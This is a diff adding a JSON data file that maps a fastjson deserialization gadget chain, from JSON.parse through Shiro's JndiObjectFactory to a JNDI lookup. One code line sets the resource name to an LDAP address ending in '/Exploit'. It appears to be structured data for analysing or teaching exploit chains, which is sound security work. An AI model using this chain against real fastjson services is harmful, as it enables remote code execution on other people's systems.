@@ -1,0 +1,52 @@
+{
+  "entry": "JSON.parse",
+  "sink": "Shiro JndiObjectFactory -> JNDI",
+  "nodes": [
+    {
+      "id": "n1",
+      "layer": 0,
+      "type": "entry",
+      "title": "入口 parse",
+      "className": "com.alibaba.fastjson.JSON",
+      "method": "parse",
+      "desc": "请求体可控。",
+      "params": [],
+      "code": "JSON.parse(text);",
+      "next": [
+        "n2"
+      ]
+    },
+    {
+      "id": "n2",
+      "layer": 3,
+      "type": "gadget",
+      "title": "JndiObjectFactory.setResourceName",
+      "className": "org.apache.shiro.jndi.JndiObjectFactory",
+      "method": "setResourceName",
+      "desc": "resourceName 指向 JNDI。",
+      "params": [
+        {
+          "name": "resourceName",
+          "value": "ldap://...",
+          "desc": "JNDI 地址"
+        }
+      ],
+      "code": "factory.setResourceName(\"ldap://127.0.0.1:1389/Exploit\");",
+      "next": [
+        "n3"
+      ]
+    },
+    {
+      "id": "n3",
+      "layer": 5,
+      "type": "sink",
+      "title": "JNDI Lookup",
+      "className": "javax.naming.InitialContext",
+      "method": "lookup",
+      "desc": "触发 lookup。",
+      "params": [],
+      "code": "ctx.lookup(resourceName);",
+      "next": []
+    }
+  ]
+}
